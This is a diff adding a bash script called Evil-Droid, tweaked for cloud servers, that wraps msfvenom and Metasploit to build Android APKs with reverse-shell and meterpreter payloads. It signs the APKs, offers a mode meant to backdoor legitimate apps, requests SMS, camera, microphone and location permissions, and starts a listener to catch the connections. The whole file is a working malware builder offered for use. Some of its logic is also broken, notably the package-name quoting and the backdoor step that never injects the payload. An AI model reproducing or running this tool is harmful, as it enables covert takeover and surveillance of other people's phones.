@@ -1,0 +1,352 @@
+#!/usr/bin/env bash
+#
+# Evil-Droid Framework v1.0 - FIXED FOR CLOUD/SSH/SERVER
+# Fixed By: YuvA
+#
+
+# resize terminal window - skip if not available
+resize -s 40 70 > /dev/null 2>&1 || true
+
+#Colors
+cyan='\e[0;36m'
+lightcyan='\e[96m'
+green='\e[0;32m'
+lightgreen='\e[1;32m'
+white='\e[1;37m'
+red='\e[1;31m'
+yellow='\e[1;33m'
+blue='\e[1;34m'
+Escape="\033";
+white="${Escape}[0m";
+RedF="${Escape}[31m";
+GreenF="${Escape}[32m";
+LighGreenF="${Escape}[92m"
+YellowF="${Escape}[33m";
+BlueF="${Escape}[34m";
+CyanF="${Escape}[36m";
+Reset="${Escape}[0m";
+
+# Check root
+[[ `id -u` -eq 0 ]] > /dev/null 2>&1 || { echo -e $red "You must be root to run the script"; echo ; exit 1; }
+
+clear
+
+# check internet
+function checkinternet()
+{
+  echo -e $blue " Checking For Internet Connection..."
+  ping -c 1 google.com > /dev/null 2>&1
+  if [[ "$?" != 0 ]]; then
+    echo -e $yellow " Checking For Internet: ${RedF}FAILED"
+    echo -e $red "This Script Needs An Active Internet Connection"
+    echo -e $yellow " Evil-Droid Exit"
+    exit 1
+  else
+    echo -e $yellow " Checking For Internet: ${LighGreenF}CONNECTED"
+  fi
+}
+
+function install_package() {
+    local package_name="\$1"
+    local display_name="\$2"
+    echo -e $yellow "[ ! ] Installing $display_name"
+    if sudo apt-get update > /dev/null 2>&1; then
+        if sudo apt-get install "$package_name" -y > /dev/null 2>&1; then
+            echo -e $green "[ ✔ ] $display_name installed"
+            return 0
+        fi
+    fi
+    echo -e $red "[ ✗ ] $display_name installation failed"
+    return 1
+}
+
+checkinternet
+sleep 2
+
+#Define options
+path=`pwd`
+lanip=`hostname -I | awk '{print \$1}'`
+publicip=`dig +short myip.opendns.com @resolver1.opendns.com 2>/dev/null` || publicip="$lanip"
+ver="v0.4"
+APKTOOL="$path/tools/apktool.jar"
+VAR1=$(cat /dev/urandom | tr -cd 'a-z' | head -c 10)
+VAR2=$(cat /dev/urandom | tr -cd 'a-z' | head -c 10)
+VAR3=$(cat /dev/urandom | tr -cd 'a-z' | head -c 10)
+VAR4=$(cat /dev/urandom | tr -cd 'a-z' | head -c 10)
+VAR5=$(cat /dev/urandom | tr -cd 'a-z' | head -c 10)
+VAR6=$(cat /dev/urandom | tr -cd 'a-z' | head -c 10)
+VAR7=$(cat /dev/urandom | tr -cd 'a-z' | head -c 10)
+VAR8=$(cat /dev/urandom | tr -cd 'a-z' | head -c 10)
+
+perms='   <uses-permission android:name="android.permission.INTERNET"/>\n    <uses-permission android:name="android.permission.READ_PHONE_STATE"/>\n    <uses-permission android:name="android.permission.SEND_SMS"/>\n    <uses-permission android:name="android.permission.RECEIVE_SMS"/>\n    <uses-permission android:name="android.permission.RECORD_AUDIO"/>\n    <uses-permission android:name="android.permission.CAMERA"/>\n    <uses-permission android:name="android.permission.ACCESS_FINE_LOCATION"/>\n    <uses-permission android:name="android.permission.ACCESS_COARSE_LOCATION"/>\n    <uses-permission android:name="android.permission.WRITE_SETTINGS"/>'
+
+spinlong () {
+    bar=" +++++++++++++++++++++++++++++++++++++++++++++++++++++++++++++"
+    barlength=${#bar}
+    i=0
+    while ((i < 100)); do
+        n=$((i*barlength / 100))
+        printf "\e[00;32m\r[%-${barlength}s]\e[00m" "${bar:0:n}"
+        ((i += RANDOM%5+2))
+        sleep 0.02
+    done
+}
+
+trap ctrl_c INT
+ctrl_c() {
+    clear
+    echo -e $red"[*] (Ctrl + C ) Detected, Trying To Exit... "
+    apache_svc_stop
+    postgresql_stop
+    exit 1
+}
+
+echo -e $blue
+sudo cat /etc/issue.net
+
+echo -e $blue ""
+echo "® Checking dependencies configuration ®"
+
+# Check dependencies
+for tool in msfconsole xterm aapt apktool keytool zipalign wget curl unzip; do
+    which $tool > /dev/null 2>&1
+    if [ "$?" -eq "0" ]; then
+        echo -e $green "[ ✔ ] $tool found"
+    else
+        echo -e $yellow "[ ! ] $tool not found - installing..."
+        install_package "$tool" "$tool" 2>/dev/null
+    fi
+    sleep 0.5
+done
+
+echo -e $green "[ ✔ ] All dependencies checked"
+
+directory="$path/evilapk"
+if [ ! -d "$directory" ]; then
+    mkdir -p "$directory"
+    echo -e $green "[ ✔ ] Output directory created: $directory"
+fi
+
+echo -e $lightgreen "╔──────────────────────────────────────────────╗"
+echo -e $lightgreen "| Evil-Droid Framework $ver - Fixed for Cloud   |"
+echo -e $lightgreen "┖──────────────────────────────────────────────┙"
+echo ""
+
+# FIXED: function lhost - works in both GUI and non-GUI
+function get_lhost() {
+    echo -e $cyan "╔══════════════════════════════════════════════════╗"
+    echo "║              SET LHOST (IP ADDRESS)             ║"
+    echo "╠══════════════════════════════════════════════════╣"
+    echo "║  Local IP: $lanip                         ║"
+    echo "║  Public IP: $publicip                      ║"
+    echo "╚══════════════════════════════════════════════════╝"
+    echo -n -e "$yellow Enter LHOST (IP address): $green"
+    read LHOST
+    if [ -z "$LHOST" ]; then
+        echo -e $red "[ ✗ ] LHOST not specified, using: $lanip"
+        LHOST="$lanip"
+    fi
+}
+
+# FIXED: function lport
+function get_lport() {
+    echo -e $cyan "╔══════════════════════════════════════════════════╗"
+    echo "║              SET LPORT (PORT NUMBER)             ║"
+    echo "╚══════════════════════════════════════════════════╝"
+    echo -n -e "$yellow Enter LPORT (default 4444): $green"
+    read LPORT
+    if [ -z "$LPORT" ]; then
+        LPORT="4444"
+    fi
+}
+
+# FIXED: function payload
+function get_payload() {
+    echo -e $cyan "╔══════════════════════════════════════════════════╗"
+    echo "║              SELECT PAYLOAD                     ║"
+    echo "╠══════════════════════════════════════════════════╣"
+    echo "║  [1] android/shell/reverse_tcp                ║"
+    echo "║  [2] android/meterpreter/reverse_tcp           ║"
+    echo "║  [3] android/meterpreter/reverse_http          ║"
+    echo "║  [4] android/meterpreter/reverse_https         ║"
+    echo "╚══════════════════════════════════════════════════╝"
+    echo -n -e "$yellow Select (1-4, default 1): $green"
+    read pay_num
+    case $pay_num in
+        2) PAYLOAD="android/meterpreter/reverse_tcp" ;;
+        3) PAYLOAD="android/meterpreter/reverse_http" ;;
+        4) PAYLOAD="android/meterpreter/reverse_https" ;;
+        *) PAYLOAD="android/shell/reverse_tcp" ;;
+    esac
+    echo -e $green "[+] Selected: $PAYLOAD"
+}
+
+function payload_name() {
+    echo -e $cyan "╔══════════════════════════════════════════════════╗"
+    echo "║              SET APK PAYLOAD NAME               ║"
+    echo "╚══════════════════════════════════════════════════╝"
+    echo -n -e "$yellow Enter APK name (without .apk): $green"
+    read apk_name
+    if [ -z "$apk_name" ]; then
+        apk_name="evilapk"
+    fi
+}
+
+function orig_apk() {
+    echo -e $cyan "╔══════════════════════════════════════════════════╗"
+    echo "║              SELECT ORIGINAL APK                 ║"
+    echo "╚══════════════════════════════════════════════════╝"
+    echo -n -e "$yellow Enter full path to APK: $green"
+    read orig
+    if [ -z "$orig" ] || [ ! -f "$orig" ]; then
+        echo -e $red "[ ✗ ] APK not found"
+        return 1
+    fi
+}
+
+function gen_payload() {
+    echo -e $yellow ""
+    echo "[*] Generating apk payload..."
+    spinlong
+    if msfvenom -p "$PAYLOAD" LHOST="$LHOST" LPORT="$LPORT" -a dalvik --platform android R -o "$apk_name.apk" > /dev/null 2>&1; then
+        echo -e $green "[ ✔ ] Payload generated: $apk_name.apk"
+        return 0
+    else
+        echo -e $red "[ ✗ ] Failed to generate payload"
+        return 1
+    fi
+}
+
+function apk_decomp() {
+    echo -e $yellow ""
+    echo "[*] Decompiling APK..."
+    spinlong
+    java -jar "$APKTOOL" d -f -o "$path/payload" "$path/$apk_name.apk" > /dev/null 2>&1
+    rm -f "$apk_name.apk"
+}
+
+function apk_comp() {
+    echo -e $yellow ""
+    echo "[*] Rebuilding APK..."
+    spinlong
+    java -jar "$APKTOOL" b "$path/payload" -o evil.apk > /dev/null 2>&1
+    rm -rf payload
+}
+
+function sign() {
+    echo -e $yellow ""
+    echo "[*] Signing APK..."
+    spinlong
+    if [ ! -f ~/.android/debug.keystore ]; then
+        mkdir -p ~/.android
+        keytool -genkey -v -keystore ~/.android/debug.keystore -storepass android -alias androiddebugkey -keypass android -keyalg RSA -keysize 2048 -validity 10000 -dname "CN=Android Debug,O=Android,C=US" > /dev/null 2>&1
+    fi
+    zipalign -v -p 4 evil.apk aligned.apk > /dev/null 2>&1
+    apksigner sign --ks ~/.android/debug.keystore --ks-key-alias androiddebugkey --ks-pass pass:android --key-pass pass:android --out "$apk_name.apk" aligned.apk > /dev/null 2>&1
+    rm -f evil.apk aligned.apk
+    echo -e $green "[ ✔ ] APK signed: $path/$apk_name.apk"
+}
+
+function listener() {
+    echo -e $cyan ""
+    echo "[*] Starting Metasploit Multi-Handler..."
+    echo "[*] LHOST: $LHOST | LPORT: $LPORT | PAYLOAD: $PAYLOAD"
+    msfconsole -q -x "use multi/handler; set LHOST $LHOST; set LPORT $LPORT; set PAYLOAD $PAYLOAD; exploit"
+}
+
+function apache_svc_start() {
+    service apache2 start > /dev/null 2>&1 && echo -e $green "[ ✔ ] Apache2 started" || echo -e $red "[ ✗ ] Apache2 failed"
+}
+function apache_svc_stop() {
+    service apache2 stop > /dev/null 2>&1 && echo -e $green "[ ✔ ] Apache2 stopped" || echo -e $red "[ ✗ ] Apache2 stop failed"
+}
+function postgresql_start() {
+    service postgresql start > /dev/null 2>&1 && echo -e $green "[ ✔ ] PostgreSQL started" || echo -e $red "[ ✗ ] PostgreSQL failed"
+}
+function postgresql_stop() {
+    service postgresql stop > /dev/null 2>&1 && echo -e $green "[ ✔ ] PostgreSQL stopped" || echo -e $red "[ ✗ ] PostgreSQL stop failed"
+}
+
+# Start services
+echo -n -e "$yellow Start services? (y/N): $green"
+read start_svc
+if [[ "$start_svc" =~ ^[Yy]$ ]]; then
+    apache_svc_start
+    postgresql_start
+fi
+
+clear
+
+# FIXED: main menu
+function main() {
+    while :
+    do
+        echo -e $lightgreen ""
+        echo "    ____             __        __         "
+        echo "   / __ )__  ____  / /_  ___ / /___  __"
+        echo "  / __  / _ \/ _ \/ __ \/ _ \/ / __ \/ _ \ "
+        echo " / /_/ /  __/  __/ /_/ /  __/ / /_/ /  __/"
+        echo "/_____/\___/\___/_.___/\___/_/\____/\___/  "
+        echo ""
+        echo -e $green "╔══════════════════════════════════════════════╗"
+        echo "|          Evil-Droid Framework $ver            |"
+        echo "|        Fixed For Cloud/SSH/Server           |"
+        echo "╚══════════════════════════════════════════════╝"
+        echo ""
+        echo -e $cyan "[1] APK MSF - Create Metasploit Payload APK"
+        echo "[2] BACKDOOR APK ORIGINAL - Embed in Original APK"
+        echo "[3] START LISTENER - Start Metasploit Handler"
+        echo "[c] CLEAN - Remove Generated Files"
+        echo "[q] QUIT - Exit"
+        echo ""
+        read -p "[?] Select>: " option
+        
+        case "$option" in 
+            1)  echo -e $lightgreen "[✔] APK MSF"
+                get_lhost
+                get_lport
+                payload_name
+                get_payload
+                gen_payload
+                apk_decomp
+                apk_comp
+                sign
+                mv "$apk_name.apk" "$path/evilapk/" 2>/dev/null
+                echo -e $green "[✔] APK saved to: $path/evilapk/$apk_name.apk"
+                listener
+                ;;
+            2)  echo -e $lightgreen "[✔] BACKDOOR APK ORIGINAL"
+                get_lhost
+                get_lport
+                payload_name
+                get_payload
+                orig_apk
+                gen_payload
+                apk_decomp
+                apk_comp
+                sign
+                mv "$apk_name.apk" "$path/evilapk/" 2>/dev/null
+                echo -e $green "[✔] APK saved to: $path/evilapk/$apk_name.apk"
+                ;;
+            3)  echo -e $lightgreen "[✔] START LISTENER"
+                get_lhost
+                get_lport
+                get_payload
+                listener
+                ;;
+            c)  rm -f "$directory"/* > /dev/null 2>&1
+                echo -e $green "[✔] Cleanup completed"
+                ;;
+            q)  echo -e $yellow " Good Bye !!"
+                apache_svc_stop
+                postgresql_stop
+                exit 0
+                ;;
+            *)  echo -e $red "【X】 Invalid option【X】"
+                sleep 1
+                ;;
+        esac
+    done
+}
+
+main
